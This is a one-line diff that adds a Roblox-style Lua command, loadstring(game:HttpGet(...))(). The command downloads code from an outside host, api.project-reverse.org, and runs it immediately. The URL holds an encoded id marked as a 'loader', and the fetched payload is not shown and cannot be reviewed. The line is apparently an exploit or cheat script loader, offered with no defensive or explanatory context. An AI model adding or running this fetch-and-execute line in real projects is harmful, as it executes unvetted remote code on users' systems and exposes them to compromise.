@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjhiMjcwMmU0LWY5YzYtNDBhYS04NWM4LWUzZGE3YWM1ZDFmOSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJ1bml2ZXJzYWwifX0"))()
